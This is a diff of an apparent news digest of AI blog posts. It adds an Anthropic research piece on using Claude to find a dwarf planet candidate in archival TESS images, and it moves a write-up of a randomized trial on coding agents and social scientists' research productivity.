-In our own solar system, the outstanding candidates are few. Extrapolating from the objects we have known, astronomers roughly estimate that about three more objects this bright remain undiscovered away from the Milky Way’s bright band, and probably more within it.10 Some have likely been photographed already without anyone noticing, as ours was more than a decade ago.
-
-It was said that Urbain Le Verrier was the man who discovered a planet “with the point of his pen” when he found Neptune. Nearly two centuries later, I was able to use Claude to discover a dwarf planet candidate in a few hours. It’s becoming clear that AI is enabling scientists to search existing datasets more widely and quickly. The open question now is how many significant discoveries are sitting in unexplored archives.
-
 ### [Unhobbling agent harnesses](https://claude.dev/blog/unhobbling-agent-harnesses/)
 2026-12-08 · Claude Blog
 Evidence: first-party · single source · full text
@@ -14352,6 +15108,66 @@ Claude does the work, and you review and approve changes before they're saved. A
 How businesses use QuickBooks in Claude
 
 More than 85,000 businesses have used QuickBooks in Claude through organic discovery alone, and 80% of them are repeat users. Many are using it to manage their business finances, with customers completing more than 120,000 reconciliations, the monthly task of matching books to bank activity that depends on accuracy.
+
+### [A new dwarf planet, hidden in public data](https://www.anthropic.com/research/new-dwarf-planet-hidden-in-public-data)
+2026-12-08 · Anthropic Research
+Evidence: first-party · single source · full text
+
+> Astronomers have found thousands of planets around other stars, but only a few dozen bodies with a size greater than 500 kilometers have been discovered in our solar system...
+
+Astronomers have found thousands of planets around other stars, but only a few dozen bodies with a size greater than 500 kilometers have been discovered in our solar system beyond Neptune. This November, a new candidate turned up in public telescope archives. It was found in parallel by a team of scientists at MIT and by Nolan Koblischke, a PhD student in astrophysics at the University of Toronto who studies galaxies. Until recently, Koblischke had never searched for a dwarf planet.
+
+Over the past three decades, astronomers have confirmed the discovery of more than 6,000 planets, but all of them are exoplanets, orbiting other stars. While there are billions of stars to search, we only have one solar system, which has been studied for centuries. As a result, finding a sizable new body that orbits the Sun is rare.
+
+In the 19th century, finding a new planet was the highest achievement in astronomy. Neptune, still the most distant planet in our solar system, was found in 1846, when Urbain Le Verrier hypothesized that a new planet could explain a slight deviation in Uranus’s orbit and predicted where astronomers should look for it. Eighty-four years passed before the hunt for another planet produced Pluto, which turned out to be smaller than our Moon. In 2005, astronomers announced they had discovered Eris, about the same size as Pluto.2 A year later, the International Astronomical Union (IAU) created a new category to clarify what counts as a planet. They classified a dwarf planet as a body that orbits the Sun and is massive enough to be round but has not cleared the orbit of other bodies.
+
+With the largest bodies in our solar system accounted for, the quest for distant planets had become a search for dwarf planets. Here, too, the list is short. Only five are officially recognized: Ceres, Pluto, Eris, Haumea, and Makemake. Four more are widely accepted as dwarf planets but not formally recognized. Beyond these, only about 20 strong candidates exceed 600 kilometers in diameter.3 Discoveries have also slowed. At least 18 very bright objects were found beyond Neptune in the 2000s, eight in the 2010s, and one between 2020 and 2025.4
+
+Part of the reason that these discoveries have ebbed might have to do with where astronomers have been looking. Some parts of the sky are much harder to search than others. These types of bodies can be detected as they can be seen moving with respect to distant stars. That’s hardest to see along the Milky Way, where crowded stars hide faint objects, so large searches have typically concentrated on emptier parts of sky.5 Fortunately, other telescopes still photographed that bright band in the Milky Way for more than a decade and made the images public.6 By directing Claude at this data, I recently found a bright new dwarf planet candidate.
+
+Two searches in parallel
+
+In October, the Vera C. Rubin Observatory announced the discovery of the brightest object beyond Neptune in more than 10 years.7 A team at MIT led by Te Han then found it in older images from TESS, a small NASA space telescope built to find exoplanets (Han et al., 2026a). The object was too faint to see in any single image, so they used a technique called shift and stack, in which images are compiled to get a clearer picture. TESS takes more than a thousand images of each patch of sky over 27 days. Because each of these images contains a little of the object’s light along with random noise from the detector and the sky, adding the images together would simply streak light across many pixels. So, before adding the images together, astronomers shift each image to follow the object’s motion, so its light falls on the same pixels every time. Stars don’t move, so they’re subtracted before stacking. For an unconfirmed object, its speed and direction are unknown, so a search has to try many possible paths.
+
+Unbeknownst to me, that team at MIT was investigating whether the same method could find objects nobody knew about—a question I was also exploring.
+
+When Claude Fable 5.2 came out in early November, I did what I usually do with a new model and gave it several challenging problems in astrophysics. One was to look for Planet 9, a full-size planet beyond Neptune that has been proposed but never observed:
+
+Please find Planet 9. Work only in your directory. Don't use more than 100 GB of storage at a time. Feel free to use the compute resources but be aware there are other people on this server. Try to find Planet 9 in public datasets. At the very least, on your journey, you could find a new candidate dwarf planet with H_V < 4.5 mag: absolute magnitude of brighter than 4.5 in the Johnson V band that can be entered into the table in https://en.wikipedia.org/wiki/List_of_possible_dwarf_planets#Brightest_unmeasured_candidates8
+
+This may sound tough, that's because it is. But you are capable of solving very tough problems, like solving nine-loops (https://www.anthropic.com/research/yes-claude-can-do-nine-loops) so take a serious crack at this.
+
+I'm inspired by stacking techniques using archival public data, e.g. see https://arxiv.org/abs/2610.40106
+
+In just under five hours, Claude found an exceptionally bright new dwarf planet candidate. It was not Planet 9, but it ranks around 20th by estimated size among known dwarf planets and candidates.
+
+How Claude searched
+
+After I gave it the initial prompt, Claude began by writing its own shift and stack software. In a field this crowded with stars, one of the trickiest steps for astronomers is subtracting out the starlight. Any starlight left behind can line up by chance when the images are stacked, mimicking a moving object. Indeed, Claude spent more effort on this than on any other part of the method, testing out several approaches on fake objects planted in real images.
+
+From there, Claude chose where to look, directing its sights at fields in the northern part of the Milky Way’s band, since that was one of the least-searched places where a dwarf planet could still be hiding. For each patch of sky, it tried up to 25,000 possible paths. Trying so many was critical to the discovery. In fact, Rice and Laughlin (2020) might have found the object in their search of the same images if only they had tried more paths.
+
+The candidate first appeared in one of those TESS fields from December 2019. One detection is not enough to go on because, invariably, trying so many paths produces convincing flukes. A real object has to be seen repeatedly in different locations as expected from gravitational motion. Claude found it again in TESS images from 2022 and 2023, then in the ground-based Zwicky Transient Facility survey. During this period of four years, the dwarf planet candidate had moved across the sky by about seven times the width of the Moon. Claude then found the object at its predicted positions in Pan-STARRS images from 2010 to 2014.
+
+Feeling fairly confident after this repeated observation, I contacted two specialists, Matt Holman and Mario Jurić, who had recently discovered a dwarf planet candidate known as 2026 ED138. Mario suggested checking archives beyond the surveys Claude had used. In an image from the Japanese Subaru telescope in Hawaii, the object sat exactly where predicted. This was the strongest evidence yet, because Claude and I had not used that image to calculate the orbit. Furthermore, Subaru confirmed the predicted position far more precisely than TESS. With Matt’s encouragement, I submitted our measurements to the Minor Planet Center, the IAU’s clearinghouse for such discoveries.
+
+From the measurements, it appears that this candidate is fairly sizable. Given its brightness and distance, we estimate that it’s 700–900 kilometers across, depending on how reflective its surface is.9 That’s about one-third the diameter of Pluto. At its farthest from the Sun, the object is nearly twice as far out as Pluto.
+
+One paper, two independent discoveries
+
+On November 16, seven days after I sent Claude my prompt, I saw that the MIT team had posted a new paper on arXiv. They had searched eight years of TESS images and found eleven new objects beyond Neptune (Han et al., 2026b). Reading down the list, I recognized that the one named TESS TNO-2 was my object!
+
+Their search was far broader than mine, and mine started from their earlier paper. But I, working with Claude, and a team at MIT had landed on the same faint point of light, each unaware of the other’s search. In fact, MIT also used AI in its work, making use of several Claude models as well as Codex for assistance with analysis code and figure generation; however, they did not have AI drive the search.
+
+When Te Han and I spoke, we realized we each had something to contribute. I had five observations from Subaru and the Isaac Newton Telescope that his team did not. To fit an orbit, we looked for the path around the Sun that best matched the observations. When we combined all of our measurements, we were able to fit an orbit with about four times the precision of his team’s original fit, particularly owing to the position measured by Subaru, which gave us more confidence in the path the object was taking. At that point, the team invited me to join their paper as a co-author.
+
+What else is in the archives?
+
+My prompt was simple enough that someone outside astronomy could have written it. And indeed, amateurs have recently used Claude and OpenAI’s models to find exoplanet candidates and a separate dwarf planet candidate roughly 600 kilometers across. An important part of what makes these searches possible is that astronomers make petabytes of data publicly accessible through archives like the Mikulski Archive for Space Telescopes, which provides the TESS images in which we discovered our dwarf planet candidate.
+
+In our own solar system, the outstanding candidates are few. Extrapolating from the objects we have known, astronomers roughly estimate that about three more objects this bright remain undiscovered away from the Milky Way’s bright band, and probably more within it.10 Some have likely been photographed already without anyone noticing, as ours was more than a decade ago.
+
+It was said that Urbain Le Verrier was the man who discovered a planet “with the point of his pen” when he found Neptune. Nearly two centuries later, I was able to use Claude to discover a dwarf planet candidate in a few hours. It’s becoming clear that AI is enabling scientists to search existing datasets more widely and quickly. The open question now is how many significant discoveries are sitting in unexplored archives.
 
 ### [A tech leader’s plan for AI governance and security](https://webflow.sysdig.com/blog/a-tech-leaders-plan-for-ai-governance-and-security)
 2026-12-08 · Falco / Sysdig Blog · Falco / Sysdig
@@ -15873,110 +16689,6 @@ Show notes
 
 Risky Bulletin: AI labs broke P256 cryptography—because tech firms are rushing to drop it
 
-### [Can coding agents accelerate social science?](https://www.anthropic.com/research/social-science-rct)
-2026-12-07 · Anthropic Research
-Evidence: first-party · single source · full text
-
-> In March 2026, we launched a randomized controlled trial to study how these coding agents affect social science researchers’ productivity
-
-Download the PDF.
-
-Over the last year, researchers have rapidly adopted coding agents. In March 2026, we launched a randomized controlled trial to study how these coding agents affect social science researchers’ productivity. We recruited researchers who hadn’t yet adopted coding agents and randomly gave 400 of them access to Claude Code. We then surveyed them and a control group over the following six months. We also followed around 250 researchers who had already adopted coding agents.
-
-We found:
-
-Regular coding agent use among the quantitative social scientists we surveyed increased from 20% in March 2026 to 40% in October 2026. Researchers who had already voluntarily adopted coding agents by the baseline survey produced more research than nonadopters. An automated LLM grader scored their work higher on quality.
-
-Researchers randomly given two months of Claude Code were more likely than the control group to use AI for data cleaning (34% vs. 25%), analysis (42% vs. 35%), and robustness checks (39% vs. 28%). After their free months ended, 31% paid for Claude Max, compared with 14% of the control group.
-
-Researchers who received Claude Code started 14% more empirical research projects than the control group but—unlike early adopters—hadn’t submitted or posted more papers after six months. Our automated grader scored their work on par with the control group.
-
-These null results on research quality and papers submitted or posted could reflect the limited range of research tasks the treated researchers applied coding agents to. Participants reported that data availability and writing, rather than coding and data management, were the key barriers to producing more and better research.
-
-Introduction
-
-Ambitious promises of AI benefits often hinge on whether AI can accelerate scientific discovery. Some parts of discovery are hard to speed up, like monitoring participants in a vaccine trial or waiting for responses to a survey. But much of science depends on careful data analysis. As quantitative social scientists, we spent substantial time wrestling with programming syntax to clean data, run regressions, and tweak charts—until a year ago. When we tried coding agents for the first time, we realized that much of this work could be automated. Beyond summarizing and drawing connections across existing research, as chatbots could do, coding agents could analyze data and produce new results.
-
-At the time, many of our colleagues hadn’t yet tried these new tools. We saw an opportunity to study, in real time, changes in how science gets done. In March 2026, we launched a randomized controlled trial in which we randomly assigned access to Claude Code (via two months of a free Claude Max account) to a subset of participants. Two coauthors (Wilmers and Lyttelton) started this investigation as an MIT research project, and the other author (Massenkoff) helped initiate a collaboration in which Anthropic provided accounts and tokens for research. We recruited participants over email, targeting quantitative social scientists actively engaged in research. In total, 1,208 respondents qualified for the study. Of these, 248 were already using coding agents; we excluded these early adopters from random assignment but included them in follow-up surveys. Of the remaining 960, we randomly assigned 400 to receive Claude Code and 560 to a control group. In May, we reported the findings of the baseline survey and described the initial sample in detail.
-
-Here, we present the results of the trial, asking how access to Claude Code changed participants’ research over the six months. To our knowledge, this is the first randomized evaluation of how sustained access to an AI tool affects researchers’ ongoing work.1 We preregistered our outcomes and model specifications. Our full analysis and write-up of the study is here.
-
-Who is adopting coding agents, and how quickly?
-
-We launched this experiment because we anticipated that researchers would rapidly adopt coding agents. By coding agents, we mean LLMs with an agentic harness like Claude Code or OpenAI’s Codex that allows them to run code and perform computer commands. When we planned the study, coding agents were accessed exclusively through command-line interfaces (CLIs) and were the only agentic harnesses widely accessible to academics. Coding agents were designed to write computer code and support software engineering, but can be used for a range of tasks beyond coding, as we discuss below.
-
-Adoption was indeed swift among our survey respondents. In Figure 1, Panel A, we estimate the rate of diffusion among social scientists whose adoption was not due to our experiment. To do this, we combine our two groups of untreated participants: control participants, who started the period with no regular coding agent use, plus early-adopter participants, who started the period as regular coding agent users and were therefore ineligible for randomization in the experiment. In this combination, the nonadopter control group is smaller than it should be (because the treated group has been removed), so we upweight it to account for this.
-
-Combining these two groups shows that regular coding agent use not driven by our experiment rose from 20% in March to 40% by early October. Note that we surveyed research-active academics in the US and Canada and disclosed that we were recruiting for an experiment that included a Claude account. So these numbers are likely higher than they would be in the overall population of quantitative social scientists.
-
-How did usage develop among the treated participants? Figure 1, Panel B, shows that they started, like the control group, at zero coding agent use, as we included only nonusers in the experiment. During the two months after we gave them free access to Claude Max, their coding agent use rose to 80%. By October, months after their free trial ended, 46% of the treated group were regularly using coding agents. This is nearly double the rate of the control group and suggests that early exposure to coding agents had an impact on researchers’ willingness to pay for coding agents. Thirty-one percent of the treated group paid for a Claude Max plan after their study credits had been exhausted, compared with 14% of the control group. This suggests that, upon random exposure to these tools, researchers found them useful enough to subsequently pay for.
-
-Early adopters of coding agents skewed toward economists, researchers at top universities, and researchers with typically male names. These differences persisted even as overall adoption rose over time. Figure 2 shows adoption among untreated participants (again, pooling control and early adopters) over time. Use steadily increased among nearly all subgroups we study. Adoption remained highest among economists, rising from 39% to 72%. Adoption among other disciplines grew less. Early-career scholars continued to adopt at a higher rate than tenured faculty. The gaps between participants with typically male and female names and between the top-ranked universities and others also persisted. Rapid diffusion hasn’t closed the gaps that appeared among early adopters.
-
-If these gaps were due to differences in exposure to coding agents, then our experimental treatment should have erased them. Figure 3 compares treated and control groups at six months. Gaps in coding agent use between disciplines narrowed somewhat in the treated group, particularly between economics and sociology, but meaningful gaps persisted—and in some cases increased. For example, six months after receiving Claude access, 66% of researchers at top-25 institutions were using a coding agent, compared with 41% outside of the top 25. These rates were 30% and 24%, respectively, in the control group. Together, these results suggest that differences in exposure to coding agents were not the main reason for gaps in uptake across groups; the same groups that adopted more rapidly outside the experiment were also more likely to continue their use after trying coding agents.
-
-Changing the craft of research
-
-What do researchers use coding agents for? Figure 4 shows that participants rarely used AI for ideation or theory generation. Instead, their use was concentrated in data cleaning, analysis, robustness checks, writing, and revising. Early adopters used AI for such tasks around twice as much across the board as the control group. Among early adopters, around two-thirds used AI for data cleaning, analysis, and robustness checks. This is consistent with patterns of Claude use observed across disciplines.
-
-Did the researchers given Claude Code start using AI the way early adopters did? For the most part, no. In the early stages of research, from ideation to data collection, there was no difference between treated and control participants. Treated researchers continued to come up with their own ideas and design their own studies mostly without AI.
-
-Their AI use did increase in some later stages of the research process: data cleaning; analysis and coding; robustness checks; and revising. Compared with the control group, treated participants were 40% more likely to use AI for data cleaning (34% vs. 25%), 20% more likely for analysis (42% vs. 35%), and 40% more likely for running robustness checks (39% vs. 28%). Free Claude accounts changed researchers’ work, particularly in the empirical core of implementing and reporting on research. However, treatment didn’t push researchers into the use patterns of early adopters. Indeed, it is possible that the CLI and coding agent interface actually narrowed treated researchers’ use of agentic AI to focus on coding, analysis, and data cleaning. Overall, treated participants used AI more similarly to the control group than to the early adopters.
-
-More and better research?
-
-To see whether access to Claude Code made researchers more productive, we asked them in the six-month survey how many papers they had started in the previous six months and how many they had posted publicly or submitted to a journal. Treated participants started 14% more empirical projects than control participants, but they didn’t submit or post significantly more papers (Figure 5A). These estimates all control for baseline characteristics and baseline output for both treated and control groups. The experiment also allowed only six months for treated participants to complete papers accelerated by coding agents. So it’s possible that these researchers will submit or post more papers in later periods.
-
-We also compared output between early adopters and the control group. Early adopters both started more empirical projects and submitted or posted more papers. The contrast in output between early adopters and treated researchers suggests that early adopters selected positively into coding agent use. However, in these comparisons we control for early adopters’ baseline productivity (their output in the six months prior to the initial survey, mostly before they had started using coding agents themselves). So early adopters not only submitted or posted more papers than the control group, but also became more productive relative to that group. Note also that in our baseline survey, early adopters were starting more projects, but not yet submitting more papers.
-
-Are coding agent users churning out more low-quality projects, as one journal’s study of AI-assisted writing suggests? In each survey, we asked participants to share a recent draft or working paper with us to assess whether coding agents affected the quality of research. An automated grader (Claude Opus 5.5) assessed both the quality of papers and the effort they would have taken without an LLM. For quality, we instructed the grader to rate papers on six dimensions and took their mean: the importance of the contribution, theoretical grounding, research design, data, the execution and robustness of the analysis, and the alignment of claims with evidence. For paper effort, we asked the grader to judge how much effort a competent team using pre-2023 tools would have needed to produce the paper, relative to published empirical papers in the same discipline. These are difficult concepts to measure, and our methods clearly can’t capture some dimensions of quality. But the measures strongly predict correlates of quality and effort.2 When we validated the measures, the quality score predicted journal placement, department status, and career stage. Quality was lowest for PhD students and peaked mid-career. The effort measure increased with the number of coauthors and research assistants, the number of tables and figures, and the existence of replication packages.
-
-At six months, early adopters’ papers scored higher than the control group’s on both quality and effort, after accounting for their baseline paper scores. Treated participants, in contrast, produced papers that scored no better or worse than the control group’s, suggesting that Claude Code access didn’t substantially raise the quality or effort of the research they pursued.
-
-One possible explanation for this result is that social science research isn’t constrained only by code but by other inputs into the process like developing ideas, designing research, and collecting data. To assess this, we asked participants which areas of research were a major constraint on producing more and better research—specifically, “How much does each of the following currently limit the quantity and quality of research you produce?” Figure 7 plots non-coding agent users’ responses to those questions against how much more the treated participants and early adopters used AI for each step in the research process.
-
-As Figure 4 showed, few researchers in the treated or control groups used AI to come up with ideas. But coming up with ideas wasn’t a commonly reported bottleneck. About a third of control participants called data cleaning and coding a moderate or major constraint, and both treated participants and early adopters used AI substantially more for that task. However, some of the most common bottlenecks were finding and accessing suitable data and actually writing the paper. For these tasks, treated participants looked quite similar to controls in their AI use, while early adopters reported substantially more AI use.
-
-These patterns suggest that access to coding agents to accelerate coding and analysis may be insufficient to improve social science output. But patterns of use among early adopters suggest that more thoroughly molding a research workflow around AI, like using coding agents to categorize a substantial corpus of qualitative text or consolidate new public data, could deliver stronger gains.
-
-Researchers’ views of the implications of AI
-
-How did exposure to coding agents change researchers’ views of AI? We asked a suite of questions about what researchers predicted for the future. We didn’t preregister most of these questions, so we treat the results as exploratory.
-
-Early adopters were more optimistic that AI would make social science better and make social scientists more productive (Figure 8). Treated participants were more optimistic than controls, on average, although the difference was small and marginally significant. Still, these patterns suggest that coding agent use is associated with greater positivity about AI’s future impact.
-
-We also asked whether participants expected AI to be as good as the best researchers by 2030 for a variety of tasks. Researchers overwhelmingly expected AI to match the best humans in data analysis (89%), data gathering (73%), and writing (70%). Fewer expected AI capabilities to match humans in the full research cycle (36%) or in deriving breakthrough findings (29%). Early adopters were more optimistic across the areas we asked about; there was very little difference between treated and control groups. Taken together, the findings suggest that random exposure to coding agents—and by extension, use of AI—didn’t change researchers’ expectations of AI’s capabilities.
-
-What other changes do researchers expect, for both collaborations in the field and the institutions through which they work? We predicted that exposure to coding agents would reduce researchers’ interest in collaborative research, but we found little difference between the control and treated groups on whether they said they were likely to coauthor their next research project.
-
-Finally, we asked researchers how they expected AI to reshape their field as a whole. Most respondents expected that by 2030, AI would be used extensively in review and publication. They also anticipated that an increase in the volume of published research would fracture scholarly communities. However, across these predictions, there were few differences by coding agent exposure.
-
-Small differences did emerge when we asked about employment, promotion, and training. Treated participants were somewhat less likely to expect labor-replacing institutional changes, such as layoffs of tenured faculty and dropping coding and statistics classes from doctoral programs. Perhaps experience with prompting coding agents showed researchers that human input remained valuable for research output.
-
-Together, these results provide mixed evidence on how exposure to coding agents affects how researchers view AI and think about the future. Researchers with ambitious expectations about the trajectory of AI capabilities selected into early adoption of coding agents. But exposure to coding agents, at least in this sample, did little to change researchers’ views relative to controls.
-
-Discussion
-
-This study evaluates the effect of coding agents on social scientists’ research productivity. Early adoption of coding agents was associated with increased research output, and this research scored higher on an LLM-based quality measure. Randomly assigning access to coding agents increased AI use and the number of projects started, but it didn’t increase the number of papers posted or submitted to journals over the course of six months, and it had no detectable impact on research quality compared with controls. Treated participants primarily increased AI use to do coding and robustness checks, without pointing it toward other bottlenecks such as finding and accessing data.
-
-Our findings suggest both challenges and potential for AI tools in accelerating science. To our knowledge, this is the first randomized controlled trial of sustained AI coding agent access on scientific output, so it could be informative for future work in other disciplines as well. The treatment amounted to a relatively small subscription fee ($200 for the two months) that changed researchers’ AI use and allowed them to initiate more research. But realizing the full potential of these tools likely requires substantial changes in scientific workflow, rather than automating individual coding tasks.
-
-This study also provides a rare evaluation of the impact of AI coding agents on productivity in knowledge work other than software engineering. It showed that researchers randomly receiving AI access mainly used it to accelerate coding and analysis, but didn’t otherwise substantially change how they worked. In contrast, early adopters of coding agents applied AI across a wider range of tasks. The workflows of these early adopters suggest that for coding agents to accelerate work other than software engineering, they may require broad and creative application to noncoding tasks.
-
-References
-
-Brodeur, Abel, David Valenta, Alexandru Marcoci, et al. 2026. “AI-Assisted Teams Outperform AI-Led Teams but Not Human-Only Teams in Assessing Research Reproducibility in Quantitative Social Science.” PNAS 123 (22): e2524747123. https://doi.org/10.1073/pnas.2524747123
-
-Gartenberg, Claudine, Sharique Hasan, Alex Murray, and Lamar Pierce. 2026. “More Versus Better: Artificial Intelligence, Incentives, and the Emerging Crisis in Peer Review.” Organization Science 37 (3). https://doi.org/10.1287/orsc.2026.ed.v37.n3
-
-Hermle, Johannes, Benjamin Jones, Lukas Althoff, Ryan Heller, Thomas Lyttelton, Carolyn Stein, Nathan Wilmers, Maxim Massenkoff, and Peter McCrory. 2026. “AI for Scientific Discovery: How Researchers Use Claude.” Anthropic. https://www.anthropic.com/research/how-researchers-use-claude
-
-Lyttelton, Thomas, Maxim Massenkoff, and Nathan Wilmers. 2026. “Coding Agents in the Social Sciences.” Anthropic. https://www.anthropic.com/research/coding-agents-social-sciences
-
-Nature Index. 2025. “2025 Research Leaders: Leading Institutions.” Nature. https://www.nature.com/nature-index/research-leaders/2025/institution/all/all/global
-
-Wang, Binglu, Weixin Liang, Jiahui Xue, Yuhui Zhang, Hancheng Cao, Dashun Wang, and Yian Yin. 2026. “Human-AI Collaboration in Science at Scale: A Global Large-Scale Randomized Field Experiment.” arXiv:2605.24180. https://arxiv.org/abs/2605.24180
-
 ### [How Anthropic's engineers turn ideas into AI agents](https://claude.com/resources/articles/how-anthropics-engineers-turn-ideas-into-ai-agents)
 2026-12-07 · Claude Blog · Anthropic
 Evidence: first-party · single source · full text
@@ -16366,6 +17078,110 @@ Demystifying evals for AI agents
 Acknowledgements
 
 Written by Abby Sticha, with contributions from Giorgio Demarchi, Alex Paris, Garvan Doyle, Joe Sweeny, Alena Fedorenko, and the rest of Anthropic's FDE team.
+
+### [Can coding agents accelerate social science?](https://www.anthropic.com/research/social-science-rct)
+2026-12-07 · Anthropic Research
+Evidence: first-party · single source · full text
+
+> In March 2026, we launched a randomized controlled trial to study how these coding agents affect social science researchers’ productivity
+
+Download the PDF.
+
+Over the last year, researchers have rapidly adopted coding agents. In March 2026, we launched a randomized controlled trial to study how these coding agents affect social science researchers’ productivity. We recruited researchers who hadn’t yet adopted coding agents and randomly gave 400 of them access to Claude Code. We then surveyed them and a control group over the following six months. We also followed around 250 researchers who had already adopted coding agents.
+
+We found:
+
+Regular coding agent use among the quantitative social scientists we surveyed increased from 20% in March 2026 to 40% in October 2026. Researchers who had already voluntarily adopted coding agents by the baseline survey produced more research than nonadopters. An automated LLM grader scored their work higher on quality.
+
+Researchers randomly given two months of Claude Code were more likely than the control group to use AI for data cleaning (34% vs. 25%), analysis (42% vs. 35%), and robustness checks (39% vs. 28%). After their free months ended, 31% paid for Claude Max, compared with 14% of the control group.
+
+Researchers who received Claude Code started 14% more empirical research projects than the control group but—unlike early adopters—hadn’t submitted or posted more papers after six months. Our automated grader scored their work on par with the control group.
+
+These null results on research quality and papers submitted or posted could reflect the limited range of research tasks the treated researchers applied coding agents to. Participants reported that data availability and writing, rather than coding and data management, were the key barriers to producing more and better research.
+
+Introduction
+
+Ambitious promises of AI benefits often hinge on whether AI can accelerate scientific discovery. Some parts of discovery are hard to speed up, like monitoring participants in a vaccine trial or waiting for responses to a survey. But much of science depends on careful data analysis. As quantitative social scientists, we spent substantial time wrestling with programming syntax to clean data, run regressions, and tweak charts—until a year ago. When we tried coding agents for the first time, we realized that much of this work could be automated. Beyond summarizing and drawing connections across existing research, as chatbots could do, coding agents could analyze data and produce new results.
+
+At the time, many of our colleagues hadn’t yet tried these new tools. We saw an opportunity to study, in real time, changes in how science gets done. In March 2026, we launched a randomized controlled trial in which we randomly assigned access to Claude Code (via two months of a free Claude Max account) to a subset of participants. Two coauthors (Wilmers and Lyttelton) started this investigation as an MIT research project, and the other author (Massenkoff) helped initiate a collaboration in which Anthropic provided accounts and tokens for research. We recruited participants over email, targeting quantitative social scientists actively engaged in research. In total, 1,208 respondents qualified for the study. Of these, 248 were already using coding agents; we excluded these early adopters from random assignment but included them in follow-up surveys. Of the remaining 960, we randomly assigned 400 to receive Claude Code and 560 to a control group. In May, we reported the findings of the baseline survey and described the initial sample in detail.
+
+Here, we present the results of the trial, asking how access to Claude Code changed participants’ research over the six months. To our knowledge, this is the first randomized evaluation of how sustained access to an AI tool affects researchers’ ongoing work.1 We preregistered our outcomes and model specifications. Our full analysis and write-up of the study is here.
+
+Who is adopting coding agents, and how quickly?
+
+We launched this experiment because we anticipated that researchers would rapidly adopt coding agents. By coding agents, we mean LLMs with an agentic harness like Claude Code or OpenAI’s Codex that allows them to run code and perform computer commands. When we planned the study, coding agents were accessed exclusively through command-line interfaces (CLIs) and were the only agentic harnesses widely accessible to academics. Coding agents were designed to write computer code and support software engineering, but can be used for a range of tasks beyond coding, as we discuss below.
+
+Adoption was indeed swift among our survey respondents. In Figure 1, Panel A, we estimate the rate of diffusion among social scientists whose adoption was not due to our experiment. To do this, we combine our two groups of untreated participants: control participants, who started the period with no regular coding agent use, plus early-adopter participants, who started the period as regular coding agent users and were therefore ineligible for randomization in the experiment. In this combination, the nonadopter control group is smaller than it should be (because the treated group has been removed), so we upweight it to account for this.
+
+Combining these two groups shows that regular coding agent use not driven by our experiment rose from 20% in March to 40% by early October. Note that we surveyed research-active academics in the US and Canada and disclosed that we were recruiting for an experiment that included a Claude account. So these numbers are likely higher than they would be in the overall population of quantitative social scientists.
+
+How did usage develop among the treated participants? Figure 1, Panel B, shows that they started, like the control group, at zero coding agent use, as we included only nonusers in the experiment. During the two months after we gave them free access to Claude Max, their coding agent use rose to 80%. By October, months after their free trial ended, 46% of the treated group were regularly using coding agents. This is nearly double the rate of the control group and suggests that early exposure to coding agents had an impact on researchers’ willingness to pay for coding agents. Thirty-one percent of the treated group paid for a Claude Max plan after their study credits had been exhausted, compared with 14% of the control group. This suggests that, upon random exposure to these tools, researchers found them useful enough to subsequently pay for.
+
+Early adopters of coding agents skewed toward economists, researchers at top universities, and researchers with typically male names. These differences persisted even as overall adoption rose over time. Figure 2 shows adoption among untreated participants (again, pooling control and early adopters) over time. Use steadily increased among nearly all subgroups we study. Adoption remained highest among economists, rising from 39% to 72%. Adoption among other disciplines grew less. Early-career scholars continued to adopt at a higher rate than tenured faculty. The gaps between participants with typically male and female names and between the top-ranked universities and others also persisted. Rapid diffusion hasn’t closed the gaps that appeared among early adopters.
+
+If these gaps were due to differences in exposure to coding agents, then our experimental treatment should have erased them. Figure 3 compares treated and control groups at six months. Gaps in coding agent use between disciplines narrowed somewhat in the treated group, particularly between economics and sociology, but meaningful gaps persisted—and in some cases increased. For example, six months after receiving Claude access, 66% of researchers at top-25 institutions were using a coding agent, compared with 41% outside of the top 25. These rates were 30% and 24%, respectively, in the control group. Together, these results suggest that differences in exposure to coding agents were not the main reason for gaps in uptake across groups; the same groups that adopted more rapidly outside the experiment were also more likely to continue their use after trying coding agents.
+
+Changing the craft of research
+
+What do researchers use coding agents for? Figure 4 shows that participants rarely used AI for ideation or theory generation. Instead, their use was concentrated in data cleaning, analysis, robustness checks, writing, and revising. Early adopters used AI for such tasks around twice as much across the board as the control group. Among early adopters, around two-thirds used AI for data cleaning, analysis, and robustness checks. This is consistent with patterns of Claude use observed across disciplines.
+
+Did the researchers given Claude Code start using AI the way early adopters did? For the most part, no. In the early stages of research, from ideation to data collection, there was no difference between treated and control participants. Treated researchers continued to come up with their own ideas and design their own studies mostly without AI.
+
+Their AI use did increase in some later stages of the research process: data cleaning; analysis and coding; robustness checks; and revising. Compared with the control group, treated participants were 40% more likely to use AI for data cleaning (34% vs. 25%), 20% more likely for analysis (42% vs. 35%), and 40% more likely for running robustness checks (39% vs. 28%). Free Claude accounts changed researchers’ work, particularly in the empirical core of implementing and reporting on research. However, treatment didn’t push researchers into the use patterns of early adopters. Indeed, it is possible that the CLI and coding agent interface actually narrowed treated researchers’ use of agentic AI to focus on coding, analysis, and data cleaning. Overall, treated participants used AI more similarly to the control group than to the early adopters.
+
+More and better research?
+
+To see whether access to Claude Code made researchers more productive, we asked them in the six-month survey how many papers they had started in the previous six months and how many they had posted publicly or submitted to a journal. Treated participants started 14% more empirical projects than control participants, but they didn’t submit or post significantly more papers (Figure 5A). These estimates all control for baseline characteristics and baseline output for both treated and control groups. The experiment also allowed only six months for treated participants to complete papers accelerated by coding agents. So it’s possible that these researchers will submit or post more papers in later periods.
+
+We also compared output between early adopters and the control group. Early adopters both started more empirical projects and submitted or posted more papers. The contrast in output between early adopters and treated researchers suggests that early adopters selected positively into coding agent use. However, in these comparisons we control for early adopters’ baseline productivity (their output in the six months prior to the initial survey, mostly before they had started using coding agents themselves). So early adopters not only submitted or posted more papers than the control group, but also became more productive relative to that group. Note also that in our baseline survey, early adopters were starting more projects, but not yet submitting more papers.
+
